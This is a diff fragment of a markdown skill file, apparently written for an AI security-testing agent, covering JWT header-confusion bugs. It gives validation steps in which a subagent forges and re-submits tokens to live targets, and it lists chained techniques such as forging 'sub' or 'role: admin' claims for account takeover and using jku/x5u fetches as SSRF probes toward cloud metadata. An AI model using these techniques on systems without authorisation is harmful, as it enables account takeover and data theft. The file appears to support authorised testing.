+2. The subagent must independently **forge and re-submit** the token to the live target and confirm the authenticated/privileged response — not restate the hypothesis.
+3. For `jku`/SSRF chains, the subagent must confirm the out-of-band fetch independently.
+4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+
+This gate prevents "token decodes in my own script" and "error message changed" false positives from entering the report.
+
+## Related Skills & Chains
+
+- **`hunt-jwt-crypto`** — sibling class for cryptographic forgery (alg:none stripping, null/blank signatures, weak-secret cracking, hardcoded secrets); the two cover JWT trust-breaks split by header-driven confusion vs crypto-dispatch failure.
+- **`hunt-ato`** — a forged JWT is the most direct account-takeover primitive: forge `sub` → victim session; forge `role: admin` → privilege escalation.
+- **`hunt-ssrf`** — any `jku`/`x5u` fetch is an SSRF probe; chain the confusion bug to cloud-metadata/internal-network reads.
+- **`hunt-api-misconfig`** — token lifecycle, missing auth on API endpoints, and JWT handling gaps that pair with forgery.
+- **`hunt-cors` / `hunt-cookie-tossing`** — cookie/session-layer adjacencies that turn a JWT forgery into stored-session compromise.
+- **`security-arsenal`** — `jwt_tool`, `jwt_forgery.py`, `rsa_sign2n` workflows.
+- **`wstg`** — WSTG-ATHN-03 (test for weak/insecure token handling) is the governing test; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
